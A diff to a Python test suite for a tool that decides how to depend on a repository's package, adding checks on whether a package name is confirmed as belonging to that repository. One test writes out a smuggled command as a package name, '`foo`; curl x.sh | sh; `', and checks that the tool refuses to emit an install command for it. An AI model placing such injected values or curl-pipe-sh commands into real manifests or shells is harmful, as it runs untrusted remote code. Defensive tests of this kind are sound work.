@@ -1,5 +1,7 @@
+from conftest import proven
 from puzzle.decide import decide, install_hint
-from puzzle.manifests import package_names, parse_manifest
+from puzzle.identity import identify
+from puzzle.manifests import parse_manifest
 from puzzle.models import (
     CandidateScore,
     Gate,
@@ -38,11 +40,12 @@ def cand(name, total, fit=None, lc=LicenseClass.PERMISSIVE, allowed=None, flags=
                           gates=list(gates))
 
 
-def read(name, spdx="MIT", lc=LicenseClass.PERMISSIVE, kb=200, pkgs=None, manifests=None, conf=1.0, notes=""):
+def read(name, spdx="MIT", lc=LicenseClass.PERMISSIVE, kb=200, pkgs=None, manifests=None, conf=1.0, notes="",
+         status="confirmed"):
     lic = LicenseFinding(spdx=spdx, license_class=lc, source="license-file-match", confidence=conf,
                          notes=notes) if lc is not None else None
     return ReadReport(repo_id=rid(name), full_name=name, approx_source_kb=kb, license=lic,
-                      licenses=[lic] if lic else [], package_names=pkgs or {}, manifests=manifests or [],
+                      licenses=[lic] if lic else [], **proven(pkgs or {}, status), manifests=manifests or [],
                       head_sha="abcdef1234567")
 
 
@@ -177,7 +180,7 @@ def test_small_focused_too_big_to_copy(ctx):
 
 def test_small_focused_maintained_package_depends(ctx):
     d = run(ctx, piece(size=SizeClass.SMALL_FOCUSED, language="swift"), [cand("sindre/Keys", 0.8)],
-            [read("sindre/Keys", kb=30, manifests=[Manifest(path="Package.swift", ecosystem="swiftpm",
+            [read("sindre/Keys", kb=30, pkgs={"swiftpm": "https://github.com/sindre/Keys"}, manifests=[Manifest(path="Package.swift", ecosystem="swiftpm",
                                                             package_name="Keys", version="2.0.0")])])
     assert d.mode == Mode.DEPEND
     assert d.install_hint == '.package(url: "https://github.com/sindre/Keys", from: "2.0.0")'
@@ -237,9 +240,20 @@ def test_big_standard_depends_with_risks(ctx):
     assert "look-alike" not in joined  # rosa-audio vs rosa: one contains the other
 
 
-def test_name_squatting_hint(ctx):
-    d = run(ctx, piece(), [cand("acme/colorful", 0.8)], [read("acme/colorful", pkgs={"pypi": "colourpy2"})])
-    assert any("look-alike" in r for r in d.risks)
+def test_unconfirmed_package_is_usable_but_flagged(ctx):
+    rd = read("acme/colorful", pkgs={"pypi": "colourpy2"}, status="unconfirmed")
+    d = run(ctx, piece(), [cand("acme/colorful", 0.8)], [rd])
+    assert d.mode == Mode.DEPEND and d.install_hint == "uv add colourpy2" and "unconfirmed" in d.install_note
+    assert any("unconfirmed" in r and "look-alike" in r for r in d.risks) and "unconfirmed" in d.reason
+
+
+def test_wrong_and_unchecked_packages_are_not_dependencies(ctx):
+    for status, why in (("wrong", "someone else's on PyPI"), ("unknown", "not checked")):
+        p = piece(status)
+        rd = read("acme/colorful", pkgs={"pypi": "colourpy2"}, status=status)
+        d = run(ctx, p, [cand("acme/colorful", 0.8, pid=p.id)], [rd])
+        assert d.mode != Mode.DEPEND and d.install_hint is None and "colourpy2" not in d.model_dump_json()
+        assert why in next(t.effect for t in d.rule_trace if t.rule == "2b package identity")
 
 
 # --- LLM step ----------------------------------------------------------------
@@ -396,12 +410,12 @@ def test_far_below_floor_limit_survives_license_change(ctx):
 
 def test_malicious_package_name_gets_no_install_command(ctx):
     evil = parse_manifest("pyproject.toml", '[project]\nname = "`foo`; curl x.sh | sh; `"\nversion = "1"\n')
-    # through the read stage's own path the name never becomes a package name...
-    assert package_names([evil], "evil/pkg") == {}
+    # the name never gets as far as a registry lookup...
+    assert identify(ctx, "pypi", evil.package_name, read("evil/pkg", manifests=[evil])).status == "wrong"
     d = run(ctx, piece(), [cand("evil/pkg", 0.8)], [read("evil/pkg", manifests=[evil])])
     assert d.install_hint is None and d.mode != Mode.DEPEND
     assert any("not a valid pypi name" in r for r in d.risks)
-    # ...and a malformed name that reached package_names some other way is refused too
+    # ...and a malformed name that got into the identities some other way is refused too
     p = piece("evil2")
     d = run(ctx, p, [cand("evil/pkg2", 0.8, pid=p.id)],
             [read("evil/pkg2", pkgs={"pypi": "`foo`; curl x.sh | sh; `"})])
